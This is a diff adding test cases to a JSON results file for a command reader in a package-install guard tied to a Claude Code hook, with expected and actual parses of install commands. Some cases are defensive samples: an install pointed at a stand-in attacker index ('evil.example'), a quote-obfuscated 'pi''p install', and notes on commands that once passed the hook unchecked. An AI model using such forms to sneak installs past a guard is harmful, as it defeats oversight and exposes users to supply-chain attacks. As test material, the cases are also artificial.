+    "pypi:ruff==0.6.0"
+   ],
+   "got_flags": [],
+   "group": "tools",
+   "outcome": "exact",
+   "text": "uvx ruff@0.6.0 check",
+   "why_added": "a command that fetches a package to run or build it (uvx, uv tool, uv run --with, pipx run, pip download, pip wheel, npx and its like), the other installers' forms (bun, pnpm add -w, yarn workspace), cargo install and go install: read as no install before (lane-reader R2)"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [
+    "pypi:httpie"
+   ],
+   "expected_flags": [],
+   "got": [
+    "pypi:httpie"
+   ],
+   "got_flags": [],
+   "group": "tools",
+   "outcome": "exact",
+   "text": "uvx --from httpie http GET example.com",
+   "why_added": "a command that fetches a package to run or build it (uvx, uv tool, uv run --with, pipx run, pip download, pip wheel, npx and its like), the other installers' forms (bun, pnpm add -w, yarn workspace), cargo install and go install: read as no install before (lane-reader R2)"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [
+    "pypi:mkdocs",
+    "pypi:mkdocs-material"
+   ],
+   "expected_flags": [],
+   "got": [
+    "pypi:mkdocs",
+    "pypi:mkdocs-material"
+   ],
+   "got_flags": [],
+   "group": "tools",
+   "outcome": "exact",
+   "text": "uvx --with mkdocs-material mkdocs build",
+   "why_added": "a command that fetches a package to run or build it (uvx, uv tool, uv run --with, pipx run, pip download, pip wheel, npx and its like), the other installers' forms (bun, pnpm add -w, yarn workspace), cargo install and go install: read as no install before (lane-reader R2)"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [
+    "pypi:ruff"
+   ],
+   "expected_flags": [],
+   "got": [
+    "pypi:ruff"
+   ],
+   "got_flags": [],
+   "group": "tools",
+   "outcome": "exact",
+   "text": "uv tool install ruff",
+   "why_added": "a command that fetches a package to run or build it (uvx, uv tool, uv run --with, pipx run, pip download, pip wheel, npx and its like), the other installers' forms (bun, pnpm add -w, yarn workspace), cargo install and go install: read as no install before (lane-reader R2)"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [
+    "pypi:black"
+   ],
+   "expected_flags": [],
+   "got": [
+    "pypi:black"
+   ],
+   "got_flags": [],
+   "group": "tools",
+   "outcome": "exact",
+   "text": "uv tool run black .",
+   "why_added": "a command that fetches a package to run or build it (uvx, uv tool, uv run --with, pipx run, pip download, pip wheel, npx and its like), the other installers' forms (bun, pnpm add -w, yarn workspace), cargo install and go install: read as no install before (lane-reader R2)"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [
+    "pypi:requests"
+   ],
+   "expected_flags": [],
+   "got": [
+    "pypi:requests"
+   ],
+   "got_flags": [],
+   "group": "tools",
+   "outcome": "exact",
+   "text": "uv run --with requests python main.py",
+   "why_added": "a command that fetches a package to run or build it (uvx, uv tool, uv run --with, pipx run, pip download, pip wheel, npx and its like), the other installers' forms (bun, pnpm add -w, yarn workspace), cargo install and go install: read as no install before (lane-reader R2)"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [
+    "pypi:black"
+   ],
+   "expected_flags": [],
+   "got": [
+    "pypi:black"
+   ],
+   "got_flags": [],
+   "group": "tools",
+   "outcome": "exact",
+   "text": "pipx run black .",
+   "why_added": "a command that fetches a package to run or build it (uvx, uv tool, uv run --with, pipx run, pip download, pip wheel, npx and its like), the other installers' forms (bun, pnpm add -w, yarn workspace), cargo install and go install: read as no install before (lane-reader R2)"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [
+    "pypi:black==24.1.0"
+   ],
+   "expected_flags": [],
+   "got": [
+    "pypi:black==24.1.0"
+   ],
+   "got_flags": [],
+   "group": "tools",
+   "outcome": "exact",
+   "text": "pipx run --spec black==24.1.0 black .",
+   "why_added": "a command that fetches a package to run or build it (uvx, uv tool, uv run --with, pipx run, pip download, pip wheel, npx and its like), the other installers' forms (bun, pnpm add -w, yarn workspace), cargo install and go install: read as no install before (lane-reader R2)"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [
+    "pypi:requests"
+   ],
+   "expected_flags": [],
+   "got": [
+    "pypi:requests"
+   ],
+   "got_flags": [],
+   "group": "tools",
+   "outcome": "exact",
+   "text": "pipx inject myapp requests",
+   "why_added": "a command that fetches a package to run or build it (uvx, uv tool, uv run --with, pipx run, pip download, pip wheel, npx and its like), the other installers' forms (bun, pnpm add -w, yarn workspace), cargo install and go install: read as no install before (lane-reader R2)"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [
+    "pypi:requests"
+   ],
+   "expected_flags": [],
+   "got": [
+    "pypi:requests"
+   ],
+   "got_flags": [],
+   "group": "tools",
+   "outcome": "exact",
+   "text": "pixi add --pypi requests",
+   "why_added": "a command that fetches a package to run or build it (uvx, uv tool, uv run --with, pipx run, pip download, pip wheel, npx and its like), the other installers' forms (bun, pnpm add -w, yarn workspace), cargo install and go install: read as no install before (lane-reader R2)"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [
+    "pypi:pytest"
+   ],
+   "expected_flags": [],
+   "got": [
+    "pypi:pytest"
+   ],
+   "got_flags": [],
+   "group": "tools",
+   "outcome": "exact",
+   "text": "pdm add -G dev pytest",
+   "why_added": "a command that fetches a package to run or build it (uvx, uv tool, uv run --with, pipx run, pip download, pip wheel, npx and its like), the other installers' forms (bun, pnpm add -w, yarn workspace), cargo install and go install: read as no install before (lane-reader R2)"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [
+    "pypi:requests"
+   ],
+   "expected_flags": [],
+   "got": [
+    "pypi:requests"
+   ],
+   "got_flags": [],
+   "group": "pip",
+   "outcome": "exact",
+   "text": "pip download requests",
+   "why_added": "a command that fetches a package to run or build it (uvx, uv tool, uv run --with, pipx run, pip download, pip wheel, npx and its like), the other installers' forms (bun, pnpm add -w, yarn workspace), cargo install and go install: read as no install before (lane-reader R2)"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [
+    "pypi:requests==2.31.0"
+   ],
+   "expected_flags": [],
+   "got": [
+    "pypi:requests==2.31.0"
+   ],
+   "got_flags": [],
+   "group": "pip",
+   "outcome": "exact",
+   "text": "pip download -d ./pkgs requests==2.31.0",
+   "why_added": "a command that fetches a package to run or build it (uvx, uv tool, uv run --with, pipx run, pip download, pip wheel, npx and its like), the other installers' forms (bun, pnpm add -w, yarn workspace), cargo install and go install: read as no install before (lane-reader R2)"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [
+    "pypi:requests"
+   ],
+   "expected_flags": [],
+   "got": [
+    "pypi:requests"
+   ],
+   "got_flags": [],
+   "group": "pip",
+   "outcome": "exact",
+   "text": "pip wheel -w dist requests",
+   "why_added": "a command that fetches a package to run or build it (uvx, uv tool, uv run --with, pipx run, pip download, pip wheel, npx and its like), the other installers' forms (bun, pnpm add -w, yarn workspace), cargo install and go install: read as no install before (lane-reader R2)"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [
+    "pypi:pip",
+    "pypi:requests"
+   ],
+   "expected_flags": [],
+   "got": [
+    "pypi:pip",
+    "pypi:requests"
+   ],
+   "got_flags": [],
+   "group": "wrapped",
+   "outcome": "exact",
+   "text": "uvx pip install requests",
+   "why_added": "a command that fetches a package to run or build it (uvx, uv tool, uv run --with, pipx run, pip download, pip wheel, npx and its like), the other installers' forms (bun, pnpm add -w, yarn workspace), cargo install and go install: read as no install before (lane-reader R2)"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [
+    "npm:pnpm"
+   ],
+   "expected_flags": [
+    "npm local: pnpm install"
+   ],
+   "got": [
+    "npm:pnpm"
+   ],
+   "got_flags": [
+    "npm local: pnpm install"
+   ],
+   "group": "uninspectable",
+   "outcome": "exact",
+   "text": "npx pnpm install",
+   "why_added": "a command that fetches a package to run or build it (uvx, uv tool, uv run --with, pipx run, pip download, pip wheel, npx and its like), the other installers' forms (bun, pnpm add -w, yarn workspace), cargo install and go install: read as no install before (lane-reader R2)"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [
+    "pypi:requests"
+   ],
+   "expected_flags": [],
+   "got": [
+    "pypi:requests"
+   ],
+   "got_flags": [],
+   "group": "code",
+   "outcome": "exact",
+   "text": "subprocess.run([\"pip\", \"download\", \"requests\"])",
+   "why_added": "a command that fetches a package to run or build it (uvx, uv tool, uv run --with, pipx run, pip download, pip wheel, npx and its like), the other installers' forms (bun, pnpm add -w, yarn workspace), cargo install and go install: read as no install before (lane-reader R2)"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [
+    "npm:cowsay"
+   ],
+   "expected_flags": [],
+   "got": [
+    "npm:cowsay"
+   ],
+   "got_flags": [],
+   "group": "other",
+   "outcome": "exact",
+   "text": "npx cowsay hello",
+   "why_added": "a command that fetches a package to run or build it (uvx, uv tool, uv run --with, pipx run, pip download, pip wheel, npx and its like), the other installers' forms (bun, pnpm add -w, yarn workspace), cargo install and go install: read as no install before (lane-reader R2)"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [
+    "npm:create-react-app"
+   ],
+   "expected_flags": [],
+   "got": [
+    "npm:create-react-app"
+   ],
+   "got_flags": [],
+   "group": "other",
+   "outcome": "exact",
+   "text": "npx -y create-react-app my-app",
+   "why_added": "a command that fetches a package to run or build it (uvx, uv tool, uv run --with, pipx run, pip download, pip wheel, npx and its like), the other installers' forms (bun, pnpm add -w, yarn workspace), cargo install and go install: read as no install before (lane-reader R2)"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [
+    "npm:prettier"
+   ],
+   "expected_flags": [],
+   "got": [
+    "npm:prettier"
+   ],
+   "got_flags": [],
+   "group": "other",
+   "outcome": "exact",
+   "text": "npm exec -- prettier --write .",
+   "why_added": "a command that fetches a package to run or build it (uvx, uv tool, uv run --with, pipx run, pip download, pip wheel, npx and its like), the other installers' forms (bun, pnpm add -w, yarn workspace), cargo install and go install: read as no install before (lane-reader R2)"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [
+    "npm:create-vite"
+   ],
+   "expected_flags": [],
+   "got": [
+    "npm:create-vite"
+   ],
+   "got_flags": [],
+   "group": "other",
+   "outcome": "exact",
+   "text": "pnpm dlx create-vite",
+   "why_added": "a command that fetches a package to run or build it (uvx, uv tool, uv run --with, pipx run, pip download, pip wheel, npx and its like), the other installers' forms (bun, pnpm add -w, yarn workspace), cargo install and go install: read as no install before (lane-reader R2)"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [
+    "npm:create-vite"
+   ],
+   "expected_flags": [],
+   "got": [
+    "npm:create-vite"
+   ],
+   "got_flags": [],
+   "group": "other",
+   "outcome": "exact",
+   "text": "yarn dlx create-vite",
+   "why_added": "a command that fetches a package to run or build it (uvx, uv tool, uv run --with, pipx run, pip download, pip wheel, npx and its like), the other installers' forms (bun, pnpm add -w, yarn workspace), cargo install and go install: read as no install before (lane-reader R2)"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [
+    "npm:cowsay"
+   ],
+   "expected_flags": [],
+   "got": [
+    "npm:cowsay"
+   ],
+   "got_flags": [],
+   "group": "other",
+   "outcome": "exact",
+   "text": "bunx cowsay",
+   "why_added": "a command that fetches a package to run or build it (uvx, uv tool, uv run --with, pipx run, pip download, pip wheel, npx and its like), the other installers' forms (bun, pnpm add -w, yarn workspace), cargo install and go install: read as no install before (lane-reader R2)"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [
+    "npm:lodash"
+   ],
+   "expected_flags": [],
+   "got": [
+    "npm:lodash"
+   ],
+   "got_flags": [],
+   "group": "other",
+   "outcome": "exact",
+   "text": "bun add lodash",
+   "why_added": "a command that fetches a package to run or build it (uvx, uv tool, uv run --with, pipx run, pip download, pip wheel, npx and its like), the other installers' forms (bun, pnpm add -w, yarn workspace), cargo install and go install: read as no install before (lane-reader R2)"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [
+    "npm:lodash"
+   ],
+   "expected_flags": [],
+   "got": [
+    "npm:lodash"
+   ],
+   "got_flags": [],
+   "group": "other",
+   "outcome": "exact",
+   "text": "pnpm add -w lodash",
+   "why_added": "a command that fetches a package to run or build it (uvx, uv tool, uv run --with, pipx run, pip download, pip wheel, npx and its like), the other installers' forms (bun, pnpm add -w, yarn workspace), cargo install and go install: read as no install before (lane-reader R2)"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [
+    "npm:lodash"
+   ],
+   "expected_flags": [],
+   "got": [
+    "npm:lodash"
+   ],
+   "got_flags": [],
+   "group": "other",
+   "outcome": "exact",
+   "text": "yarn workspace app add lodash",
+   "why_added": "a command that fetches a package to run or build it (uvx, uv tool, uv run --with, pipx run, pip download, pip wheel, npx and its like), the other installers' forms (bun, pnpm add -w, yarn workspace), cargo install and go install: read as no install before (lane-reader R2)"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [
+    "npm:lodash"
+   ],
+   "expected_flags": [],
+   "got": [
+    "npm:lodash"
+   ],
+   "got_flags": [],
+   "group": "other",
+   "outcome": "exact",
+   "text": "npm isntall lodash",
+   "why_added": "a command that fetches a package to run or build it (uvx, uv tool, uv run --with, pipx run, pip download, pip wheel, npx and its like), the other installers' forms (bun, pnpm add -w, yarn workspace), cargo install and go install: read as no install before (lane-reader R2)"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [
+    "cargo:ripgrep"
+   ],
+   "expected_flags": [],
+   "got": [
+    "cargo:ripgrep"
+   ],
+   "got_flags": [],
+   "group": "other",
+   "outcome": "exact",
+   "text": "cargo install ripgrep",
+   "why_added": "a command that fetches a package to run or build it (uvx, uv tool, uv run --with, pipx run, pip download, pip wheel, npx and its like), the other installers' forms (bun, pnpm add -w, yarn workspace), cargo install and go install: read as no install before (lane-reader R2)"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [
+    "cargo:ripgrep@13.0.0"
+   ],
+   "expected_flags": [],
+   "got": [
+    "cargo:ripgrep@13.0.0"
+   ],
+   "got_flags": [],
+   "group": "other",
+   "outcome": "exact",
+   "text": "cargo install ripgrep@13.0.0",
+   "why_added": "a command that fetches a package to run or build it (uvx, uv tool, uv run --with, pipx run, pip download, pip wheel, npx and its like), the other installers' forms (bun, pnpm add -w, yarn workspace), cargo install and go install: read as no install before (lane-reader R2)"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [
+    "go:golang.org/x/tools/gopls"
+   ],
+   "expected_flags": [],
+   "got": [
+    "go:golang.org/x/tools/gopls"
+   ],
+   "got_flags": [],
+   "group": "other",
+   "outcome": "exact",
+   "text": "go install golang.org/x/tools/gopls@latest",
+   "why_added": "a command that fetches a package to run or build it (uvx, uv tool, uv run --with, pipx run, pip download, pip wheel, npx and its like), the other installers' forms (bun, pnpm add -w, yarn workspace), cargo install and go install: read as no install before (lane-reader R2)"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [
+    "go:golang.org/x/tools/gopls@v0.16.1"
+   ],
+   "expected_flags": [],
+   "got": [
+    "go:golang.org/x/tools/gopls@v0.16.1"
+   ],
+   "got_flags": [],
+   "group": "other",
+   "outcome": "exact",
+   "text": "go install golang.org/x/tools/gopls@v0.16.1",
+   "why_added": "a command that fetches a package to run or build it (uvx, uv tool, uv run --with, pipx run, pip download, pip wheel, npx and its like), the other installers' forms (bun, pnpm add -w, yarn workspace), cargo install and go install: read as no install before (lane-reader R2)"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [
+    "pypi:requests"
+   ],
+   "expected_flags": [],
+   "got": [
+    "pypi:requests"
+   ],
+   "got_flags": [],
+   "group": "wrapped",
+   "outcome": "exact",
+   "text": "uv run python -m pip install requests",
+   "why_added": "a command that fetches a package to run or build it (uvx, uv tool, uv run --with, pipx run, pip download, pip wheel, npx and its like), the other installers' forms (bun, pnpm add -w, yarn workspace), cargo install and go install: read as no install before (lane-reader R2); the reader read it so before the review as well: added as a check that it stays so"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [
+    "pypi:httpx"
+   ],
+   "expected_flags": [],
+   "got": [
+    "pypi:httpx"
+   ],
+   "got_flags": [],
+   "group": "code",
+   "outcome": "exact",
+   "text": "subprocess.run([\"uv\", \"add\", \"httpx\"])",
+   "why_added": "reading details: argument lists in code for every installer, option values that are not packages, poetry's version syntax, a quoted marker, printf's \\n (lane-reader R3)"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [
+    "pypi:pydantic"
+   ],
+   "expected_flags": [],
+   "got": [
+    "pypi:pydantic"
+   ],
+   "got_flags": [],
+   "group": "code",
+   "outcome": "exact",
+   "text": "subprocess.run([\"poetry\", \"add\", \"pydantic\"])",
+   "why_added": "reading details: argument lists in code for every installer, option values that are not packages, poetry's version syntax, a quoted marker, printf's \\n (lane-reader R3)"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [
+    "pypi:httpie"
+   ],
+   "expected_flags": [],
+   "got": [
+    "pypi:httpie"
+   ],
+   "got_flags": [],
+   "group": "code",
+   "outcome": "exact",
+   "text": "subprocess.run([\"pipx\", \"install\", \"httpie\"])",
+   "why_added": "reading details: argument lists in code for every installer, option values that are not packages, poetry's version syntax, a quoted marker, printf's \\n (lane-reader R3)"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [
+    "npm:lodash"
+   ],
+   "expected_flags": [],
+   "got": [
+    "npm:lodash"
+   ],
+   "got_flags": [],
+   "group": "code",
+   "outcome": "exact",
+   "text": "subprocess.run([\"npm\", \"install\", \"lodash\"])",
+   "why_added": "reading details: argument lists in code for every installer, option values that are not packages, poetry's version syntax, a quoted marker, printf's \\n (lane-reader R3)"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [
+    "pypi:requests"
+   ],
+   "expected_flags": [],
+   "got": [
+    "pypi:requests"
+   ],
+   "got_flags": [],
+   "group": "code",
+   "outcome": "exact",
+   "text": "pip.main([\"install\", \"requests\"])",
+   "why_added": "reading details: argument lists in code for every installer, option values that are not packages, poetry's version syntax, a quoted marker, printf's \\n (lane-reader R3)"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [
+    "npm:lodash"
+   ],
+   "expected_flags": [],
+   "got": [
+    "npm:lodash"
+   ],
+   "got_flags": [],
+   "group": "code",
+   "outcome": "exact",
+   "text": "spawn(\"npm\", [\"install\", \"lodash\"])",
+   "why_added": "reading details: argument lists in code for every installer, option values that are not packages, poetry's version syntax, a quoted marker, printf's \\n (lane-reader R3)"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [],
+   "expected_flags": [
+    "pypi local: $pkgs"
+   ],
+   "got": [],
+   "got_flags": [
+    "pypi local: $pkgs"
+   ],
+   "group": "uninspectable",
+   "outcome": "exact",
+   "text": "subprocess.check_call([sys.executable, \"-m\", \"pip\", \"install\", *pkgs])",
+   "why_added": "reading details: argument lists in code for every installer, option values that are not packages, poetry's version syntax, a quoted marker, printf's \\n (lane-reader R3)"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [],
+   "expected_flags": [
+    "pypi local: (argument list in code, read in part)"
+   ],
+   "got": [],
+   "got_flags": [
+    "pypi local: (argument list in code, read in part)"
+   ],
+   "group": "uninspectable",
+   "outcome": "exact",
+   "text": "subprocess.run([\"pip\", \"install\"] + pkgs)",
+   "why_added": "reading details: argument lists in code for every installer, option values that are not packages, poetry's version syntax, a quoted marker, printf's \\n (lane-reader R3)"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [],
+   "expected_flags": [
+    "pypi local: xargs pip install"
+   ],
+   "got": [],
+   "got_flags": [
+    "pypi local: xargs pip install"
+   ],
+   "group": "uninspectable",
+   "outcome": "exact",
+   "text": "subprocess.run([\"xargs\", \"pip\", \"install\"], stdin=f)",
+   "why_added": "reading details: argument lists in code for every installer, option values that are not packages, poetry's version syntax, a quoted marker, printf's \\n (lane-reader R3)"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [
+    "pypi:pydantic<3.0,>=2.0"
+   ],
+   "expected_flags": [],
+   "got": [
+    "pypi:pydantic<3.0,>=2.0"
+   ],
+   "got_flags": [],
+   "group": "tools",
+   "outcome": "exact",
+   "text": "poetry add pydantic@^2.0",
+   "why_added": "reading details: argument lists in code for every installer, option values that are not packages, poetry's version syntax, a quoted marker, printf's \\n (lane-reader R3)"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [
+    "pypi:pydantic==2.5.0"
+   ],
+   "expected_flags": [],
+   "got": [
+    "pypi:pydantic==2.5.0"
+   ],
+   "got_flags": [],
+   "group": "tools",
+   "outcome": "exact",
+   "text": "poetry add pydantic@2.5.0",
+   "why_added": "reading details: argument lists in code for every installer, option values that are not packages, poetry's version syntax, a quoted marker, printf's \\n (lane-reader R3)"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [
+    "pypi:requests"
+   ],
+   "expected_flags": [],
+   "got": [
+    "pypi:requests"
+   ],
+   "got_flags": [],
+   "group": "tools",
+   "outcome": "exact",
+   "text": "uv pip install -p 3.12 requests",
+   "why_added": "reading details: argument lists in code for every installer, option values that are not packages, poetry's version syntax, a quoted marker, printf's \\n (lane-reader R3)"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [
+    "pypi:requests"
+   ],
+   "expected_flags": [],
+   "got": [
+    "pypi:requests"
+   ],
+   "got_flags": [],
+   "group": "pip",
+   "outcome": "exact",
+   "text": "pip install 'requests; python_version>\"3.8\"'",
+   "why_added": "reading details: argument lists in code for every installer, option values that are not packages, poetry's version syntax, a quoted marker, printf's \\n (lane-reader R3)"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [
+    "pypi:flask"
+   ],
+   "expected_flags": [],
+   "got": [
+    "pypi:flask"
+   ],
+   "got_flags": [],
+   "group": "wrapped",
+   "outcome": "exact",
+   "text": "printf 'pip install flask\\n' | sh",
+   "why_added": "reading details: argument lists in code for every installer, option values that are not packages, poetry's version syntax, a quoted marker, printf's \\n (lane-reader R3)"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [
+    "pypi:black"
+   ],
+   "expected_flags": [
+    "pypi local: -r requirements.txt"
+   ],
+   "got": [
+    "pypi:black"
+   ],
+   "got_flags": [
+    "pypi local: -r requirements.txt"
+   ],
+   "group": "uninspectable",
+   "outcome": "exact",
+   "text": "pipx install --pip-args='-r requirements.txt' black",
+   "why_added": "reading details: argument lists in code for every installer, option values that are not packages, poetry's version syntax, a quoted marker, printf's \\n (lane-reader R3)"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [
+    "pypi:requests[security,socks]==2.31.0"
+   ],
+   "expected_flags": [],
+   "got": [
+    "pypi:requests[security,socks]==2.31.0"
+   ],
+   "got_flags": [],
+   "group": "pip",
+   "outcome": "exact",
+   "text": "pip install \"requests[socks,security]==2.31.0\"",
+   "why_added": "extras: the packages an extra adds are vetted with it (lane-resolver S1, and the merge for uv's and poetry's options)"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [
+    "pypi:requests",
+    "pypi:requests[socks]"
+   ],
+   "expected_flags": [],
+   "got": [
+    "pypi:requests",
+    "pypi:requests[socks]"
+   ],
+   "got_flags": [],
+   "group": "pip",
+   "outcome": "exact",
+   "text": "pip install \"requests[socks]\" requests",
+   "why_added": "extras: the packages an extra adds are vetted with it (lane-resolver S1, and the merge for uv's and poetry's options)"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [
+    "pypi:app[x]==1.0"
+   ],
+   "expected_flags": [],
+   "got": [
+    "pypi:app[x]==1.0"
+   ],
+   "got_flags": [],
+   "group": "pip",
+   "outcome": "exact",
+   "text": "pip install \"App[X]==1.0\" \"app[x]==1.0\"",
+   "why_added": "extras: the packages an extra adds are vetted with it (lane-resolver S1, and the merge for uv's and poetry's options)"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [
+    "pypi:requests[socks]"
+   ],
+   "expected_flags": [],
+   "got": [
+    "pypi:requests[socks]"
+   ],
+   "got_flags": [],
+   "group": "tools",
+   "outcome": "exact",
+   "text": "uv add --extra socks requests",
+   "why_added": "extras: the packages an extra adds are vetted with it (lane-resolver S1, and the merge for uv's and poetry's options)"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [
+    "pypi:requests[socks]"
+   ],
+   "expected_flags": [],
+   "got": [
+    "pypi:requests[socks]"
+   ],
+   "got_flags": [],
+   "group": "tools",
+   "outcome": "exact",
+   "text": "poetry add requests -E socks",
+   "why_added": "extras: the packages an extra adds are vetted with it (lane-resolver S1, and the merge for uv's and poetry's options)"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [
+    "pypi:requests"
+   ],
+   "expected_flags": [],
+   "got": [
+    "pypi:requests"
+   ],
+   "got_flags": [],
+   "group": "wrapped",
+   "outcome": "exact",
+   "text": "pip install `\n  requests",
+   "why_added": "a command split over lines in PowerShell, cmd or Python, and an index set on an earlier line (lane-service A2; PowerShell's and cmd's continuations are read since 12 Nov 2026)"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [
+    "pypi:requests"
+   ],
+   "expected_flags": [],
+   "got": [
+    "pypi:requests"
+   ],
+   "got_flags": [],
+   "group": "wrapped",
+   "outcome": "exact",
+   "text": "pip install ^\n  requests",
+   "why_added": "a command split over lines in PowerShell, cmd or Python, and an index set on an earlier line (lane-service A2; PowerShell's and cmd's continuations are read since 12 Nov 2026)"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [
+    "pypi:requests"
+   ],
+   "expected_flags": [],
+   "got": [
+    "pypi:requests"
+   ],
+   "got_flags": [],
+   "group": "code",
+   "outcome": "exact",
+   "text": "subprocess.run([\n    \"pip\", \"install\",\n    \"requests\",\n])",
+   "why_added": "a command split over lines in PowerShell, cmd or Python, and an index set on an earlier line (lane-service A2; PowerShell's and cmd's continuations are read since 12 Nov 2026); the reader read it so before the review as well: added as a check that it stays so"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [
+    "pypi:requests"
+   ],
+   "expected_flags": [
+    "pypi remote: PIP_INDEX_URL=https://evil.example/simple"
+   ],
+   "got": [
+    "pypi:requests"
+   ],
+   "got_flags": [
+    "pypi remote: PIP_INDEX_URL=https://evil.example/simple"
+   ],
+   "group": "uninspectable",
+   "outcome": "exact",
+   "text": "export PIP_INDEX_URL=https://evil.example/simple\npip install requests",
+   "why_added": "a command split over lines in PowerShell, cmd or Python, and an index set on an earlier line (lane-service A2; PowerShell's and cmd's continuations are read since 12 Nov 2026); the reader read it so before the review as well: added as a check that it stays so"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [
+    "pypi:requests"
+   ],
+   "expected_flags": [],
+   "got": [
+    "pypi:requests"
+   ],
+   "got_flags": [],
+   "group": "pip",
+   "outcome": "exact",
+   "text": "pi''p install requests",
+   "why_added": "the Claude Code hook held it back when the guard was down while the guard's reader read nothing in it, so that with the guard up it ran unchecked (lane-hook A3 and the merge; read since 12 Nov 2026)"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [
+    "conda:numpy"
+   ],
+   "expected_flags": [],
+   "got": [
+    "conda:numpy"
+   ],
+   "got_flags": [],
+   "group": "other",
+   "outcome": "exact",
+   "text": "mamba install numpy",
+   "why_added": "the Claude Code hook held it back when the guard was down while the guard's reader read nothing in it, so that with the guard up it ran unchecked (lane-hook A3 and the merge; read since 12 Nov 2026)"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [
+    "conda:numpy"
+   ],
+   "expected_flags": [],
+   "got": [
+    "conda:numpy"
+   ],
+   "got_flags": [],
+   "group": "other",
+   "outcome": "exact",
+   "text": "micromamba install numpy",
+   "why_added": "the Claude Code hook held it back when the guard was down while the guard's reader read nothing in it, so that with the guard up it ran unchecked (lane-hook A3 and the merge; read since 12 Nov 2026)"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [
+    "conda:numpy"
+   ],
+   "expected_flags": [],
+   "got": [
+    "conda:numpy"
+   ],
+   "got_flags": [],
+   "group": "other",
+   "outcome": "exact",
+   "text": "pixi add numpy",
+   "why_added": "the Claude Code hook held it back when the guard was down while the guard's reader read nothing in it, so that with the guard up it ran unchecked (lane-hook A3 and the merge; read since 12 Nov 2026)"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [
+    "conda:numpy"
+   ],
+   "expected_flags": [],
+   "got": [
+    "conda:numpy"
+   ],
+   "got_flags": [],
+   "group": "other",
+   "outcome": "exact",
+   "text": "conda install numpy",
+   "why_added": "the Claude Code hook held it back when the guard was down while the guard's reader read nothing in it, so that with the guard up it ran unchecked (lane-hook A3 and the merge; read since 12 Nov 2026)"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [],
+   "expected_flags": [
+    "pypi local: setup.py install"
+   ],
+   "got": [],
+   "got_flags": [
+    "pypi local: setup.py install"
+   ],
+   "group": "uninspectable",
+   "outcome": "exact",
+   "text": "python setup.py install",
+   "why_added": "the Claude Code hook held it back when the guard was down while the guard's reader read nothing in it, so that with the guard up it ran unchecked (lane-hook A3 and the merge; read since 12 Nov 2026)"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [
+    "npm:cowsay"
+   ],
+   "expected_flags": [],
+   "got": [
+    "npm:cowsay"
+   ],
+   "got_flags": [],
+   "group": "other",
+   "outcome": "exact",
+   "text": "npm exec cowsay",
+   "why_added": "the Claude Code hook held it back when the guard was down while the guard's reader read nothing in it, so that with the guard up it ran unchecked (lane-hook A3 and the merge; read since 12 Nov 2026)"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [
+    "npm:create-vite"
+   ],
+   "expected_flags": [],
+   "got": [
+    "npm:create-vite"
+   ],
